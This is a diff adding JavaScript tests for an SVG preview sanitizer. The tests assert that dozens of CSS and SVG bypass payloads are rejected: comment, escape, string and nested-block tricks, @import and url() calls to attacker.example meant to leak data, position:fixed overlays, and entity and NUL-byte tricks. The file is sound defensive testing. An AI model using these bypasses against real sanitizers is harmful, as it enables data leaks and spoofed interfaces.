@@ -227,7 +227,14 @@ describe("preview SVG safety", () => {
       );
     }
     assert.doesNotThrow(() =>
-      assertSelfContainedPreviewSvg('<svg><style>text { fill: url(/* local */ #fill); }</style><text>ok</text></svg>'),
+      assertSelfContainedPreviewSvg('<svg><style>text { fill: /* local */ url(#fill); }</style><text>ok</text></svg>'),
+    );
+    assert.doesNotThrow(() =>
+      assertSelfContainedPreviewSvg('<svg><style>text { fill: url("#fill" /* local */); }</style><text>ok</text></svg>'),
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>text { fill: url(/* local */ #fill); }</style><text>ok</text></svg>'),
+      /malformed SVG CSS/,
     );
     assert.doesNotThrow(() =>
       assertSelfContainedPreviewSvg(
@@ -720,5 +727,183 @@ describe("preview SVG safety", () => {
       () => assertSelfContainedPreviewSvg('<svg><style>text { fill: u/*hidden*/rl(//example.com/a.svg#x); }</style></svg>'),
       /CSS resource/,
     );
+  });
+
+  it("closes CSS Syntax Level 3 comment, escape, string-url, and nested-block bypasses", () => {
+    // Bypass A: `/*` inside CSS strings must not swallow subsequent rules.
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{content:"/*"}.b{background:url("https://attacker.example/leak")}</style></svg>'),
+      /CSS resource/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg("<svg><style>.a{content:'/*'}.b{position:fixed;inset:0}</style></svg>"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{content:"/*"}:host{color:red}</style></svg>'),
+      /shadow CSS/,
+    );
+
+    // Bypass B: CSS escapes must not synthesize comments or structural delimiters.
+    assert.throws(
+      () => assertSelfContainedPreviewSvg(String.raw`<svg><style>@layer \2f\2a;@import url("https://attacker.example/evil.css");</style></svg>`),
+      /CSS resource/,
+    );
+
+    // Bypass C: `url(#` inside strings must not mask external `url(...)` references.
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{content:"url(#";background:url("https://attacker.example/leak")}</style></svg>'),
+      /CSS resource/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><rect fill=\'"url(#" url("https://attacker.example/leak")\'/></svg>'),
+      /CSS resource/,
+    );
+
+    // Bypass D: `}` inside strings and nested blocks must not hide viewport-escaping declarations.
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{content:"}";position:fixed;inset:0;z-index:999999}</style></svg>'),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>@media all{.ok{color:red}.evil{position:fixed;inset:0}}</style></svg>'),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{&{position:fixed;inset:0}}</style></svg>'),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{.b{color:red}position:fixed}</style></svg>'),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg(String.raw`<svg><style>.a{p\6fsition:f\69xed}</style></svg>`),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{position/*c*/:/*c*/fixed}</style></svg>'),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{--p:fixed;position:var(--p)}</style></svg>'),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>svg{position:absolute}svg{inset:0}</style></svg>'),
+      /viewport-escaping CSS/,
+    );
+
+    // Unquoted url-token with `/*`, forbidden resource functions, shadow selectors, and fail-closed syntax.
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{fill:url(https://attacker.example/leak/*)}</style></svg>'),
+      /CSS resource/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{fill:url(#a/*);background:url(https://attacker.example/leak/*)}</style></svg>'),
+      /CSS resource/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{background:src("https://attacker.example/leak")}</style></svg>'),
+      /CSS resource/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{background:cross-fade(50% "https://attacker.example/leak", transparent)}</style></svg>'),
+      /CSS resource/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>.a{background:element(#host)}</style></svg>'),
+      /CSS resource/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>:/*c*/host{color:red}</style></svg>'),
+      /shadow CSS/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg(String.raw`<svg><style>::sl\6ftted(*){display:block}</style></svg>`),
+      /shadow CSS/,
+    );
+    assert.throws(
+      () => assertSelfContainedPreviewSvg('<svg><style>&#x2f;*;svg{position:fixed;inset:0}*&#x2f;</style></svg>'),
+      /viewport-escaping CSS/,
+    );
+    for (const malformed of [
+      '<svg><style>/* unclosed comment</style></svg>',
+      '<svg><style>.a{content:"unclosed}</style></svg>',
+      '<svg><style>.a{content:"bad\nstring"}</style></svg>',
+      '<svg><style>.a{fill:url(#a b)}</style></svg>',
+      '<svg><style>.a{color:red</style></svg>',
+      '<svg><style>.a{fill:url("#ok" cross-origin(anonymous))}</style></svg>',
+    ]) {
+      assert.throws(() => assertSelfContainedPreviewSvg(malformed), /malformed SVG CSS/);
+    }
+
+    // Legitimate Mermaid styles continue to pass.
+    for (const safe of [
+      '<svg><style>/* comment */ .node { font-family: "trebuchet ms", verdana; fill: url(#arrowhead); content: "a}b"; --position: fixed; --inset: 0; } @keyframes dash { to { stroke-dashoffset: 0; } } @supports (position: fixed) { .node { fill: #fff; } }</style></svg>',
+      '<svg><style>.node { fill: url(#a/*); content: "url(#"; }</style></svg>',
+      '<svg><style>.node { content: "/*"; fill: #fff; } .other { stroke: #000; }</style></svg>',
+      '<svg><style>.a{position:relative}.b{position:static}.c{position:relative !important}</style></svg>',
+      '<svg><style>/* a &amp; b */ text { content: "a &lt; b"; }</style></svg>',
+      '<svg><text style=\'fill:url(&quot;#ok&quot;)\'>x</text></svg>',
+      "<svg><style/></svg>",
+    ]) {
+      assert.doesNotThrow(() => assertSelfContainedPreviewSvg(safe));
+    }
+  });
+
+  it("closes position allowlist, self-closing style, comment entity, entity case, and NUL URL bypasses", () => {
+    for (const svg of [
+      '<svg><style>@function --p(){result:fixed}svg{position:--p();inset:0}</style></svg>',
+      '<svg style="position:--p();inset:0"><style>@function --p(){result:fixed}</style></svg>',
+      '<svg><style>@function --p(){result:absolute}svg{position:--p();inset:0}</style></svg>',
+      String.raw`<svg><style>@function --p(){result:fixed}svg{position:--\70();inset:0}</style></svg>`,
+      '<svg><style>svg{position:-webkit-sticky;top:0}</style></svg>',
+      '<svg><style>svg{position:first-valid(fixed)}</style></svg>',
+      '<svg><style>svg{position:toggle(static, fixed)}</style></svg>',
+      '<svg><style>svg{position:relative fixed}</style></svg>',
+      '<svg><style>svg{position:relative !important extra}</style></svg>',
+      '<svg><style>svg{position:absolute;position-area:center}</style></svg>',
+      '<svg><style>svg{position:absolute;inset-area:span-all}</style></svg>',
+    ]) {
+      assert.throws(() => assertSelfContainedPreviewSvg(svg), /viewport-escaping CSS/, svg);
+    }
+
+    for (const svg of [
+      '<svg><desc><style/>svg{position:fixed}/*</desc></svg>',
+      '<svg><title><style/>@import "https://attacker.example/evil.css";/*</title></svg>',
+      '<svg><desc><g><style/>svg{position:fixed}/*</g></desc></svg>',
+      '<svg><foreignObject><div/></foreignObject><style/>svg{position:fixed}/*</svg>',
+      '<svg><desc><a/></desc><style/>svg{position:fixed}/*</svg>',
+      '<svg><desc/><style/>svg{position:fixed}/*</svg>',
+      '<svg><foreignObject/><style/>svg{position:fixed}/*</svg>',
+    ]) {
+      assert.throws(() => assertSelfContainedPreviewSvg(svg), /style must contain text only/, svg);
+    }
+
+    for (const svg of [
+      '<svg><style>/*&ast;/svg{position:fixed}/*&ast;*/</style></svg>',
+      '<svg><style>/*&ast;/@import "https://attacker.example/evil.css";/*&ast;*/</style></svg>',
+      '<svg><text style="/*&ast;/position:fixed;/*&ast;*/">x</text></svg>',
+      '<svg><rect fill="/*&ast;/url(https://attacker.example/leak)/*&ast;*/"/></svg>',
+      '<svg><text style="&SOL;*;position:fixed;*&SOL;">x</text></svg>',
+      '<svg><text style="content:&APOS;;position:fixed;&APOS;">x</text></svg>',
+    ]) {
+      assert.throws(
+        () => assertSelfContainedPreviewSvg(svg),
+        /character references|viewport-escaping CSS/,
+        svg,
+      );
+    }
+
+    for (const svg of [
+      '<svg><image href="&#0;#ok" width="10" height="10"/></svg>',
+      '<svg><image href="&#x0000;#ok" width="10" height="10"/></svg>',
+      '<svg><image href="&#xD800;#ok" width="10" height="10"/></svg>',
+      '<svg><image href="&#x110000;#ok" width="10" height="10"/></svg>',
+      '<svg><image href="\0#ok" width="10" height="10"/></svg>',
+    ]) {
+      assert.throws(() => assertSelfContainedPreviewSvg(svg), /external resource/, svg);
+    }
   });
 });
